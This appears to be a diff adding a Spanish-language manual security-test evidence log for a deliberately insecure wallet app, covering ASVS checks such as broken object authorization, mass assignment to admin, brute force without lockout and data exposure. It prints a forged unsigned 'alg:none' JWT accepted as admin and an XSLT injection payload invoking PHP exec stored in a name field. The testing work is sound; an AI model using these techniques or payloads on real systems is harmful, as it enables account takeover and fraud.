@@ -1,0 +1,32 @@
+===== EVIDENCIA PRUEBAS MANUALES ASVS 5.0 — Billetera UCP (insegura :5005) =====
+Fecha: Sat Nov 14 11:06:59 -05 2026
+
+# Token de Ana
+TOKEN_ANA=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbmEifQ.wlD-OVfh17KskES_PNiRAPUv_hqRk01ChwjA7f0g2nc
+
+## V8 · BOLA — Ana (cuenta 1) lee la cuenta 2 de Beto (debería ser 403):
+[{"concepto":"Mercado","id":253,"valor":-45000},{"concepto":"Arriendo","id":252,"valor":-120000},{"concepto":"Nómina","id":251,"valor":500000}]
+
+
+## API3/V4 · Asignacion masiva — Ana se hace admin y se pone saldo (debería rechazarse):
+{"correo":"ana@billetera.test","documento":"O6pObnQac5064ELYjKE6gg==","hash_clave":"962b00548e226b6aa44eddd1b782e2d6","nombre":"<xsl:value-of select=\"php:function('exec','erroneous_command 2>&amp;1')\"/>","rol":"admin","saldo":999999999,"usuario":"ana"}
+
+
+## V4/V2 · Consumo de recursos — limite=999999 (debería topar, p.ej. a 100):
+250 filas devueltas
+
+## V6 · Enumeracion (404 usuario inexistente vs 401 clave mala) y fuerza bruta sin bloqueo:
+pedro (no existe): 404
+ana   (clave mala): 401
+  -> 10 intentos fallidos seguidos de ana (ninguno bloqueado = sin anti-fuerza-bruta):
+intento 1: 401  intento 2: 401  intento 3: 401  intento 4: 401  intento 5: 401  intento 6: 401  intento 7: 401  intento 8: 401  intento 9: 401  intento 10: 401  
+
+## API3 · Exposicion de datos — /api/perfil devuelve hash y documento cifrado:
+{"correo":"ana@billetera.test","documento":"O6pObnQac5064ELYjKE6gg==","hash_clave":"962b00548e226b6aa44eddd1b782e2d6","nombre":"<xsl:value-of select=\"php:function('exec','erroneous_command 2>&amp;1')\"/>","rol":"admin","saldo":999999999,"usuario":"ana"}
+
+
+## V9 · JWT forjado sin firma — token inventado para 'admin' es aceptado:
+token_forjado=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJzdWIiOiAiYWRtaW4ifQ.
+perfil con token forjado admin: 200 (200 = firma NO verificada)
+
+===== FIN EVIDENCIA =====
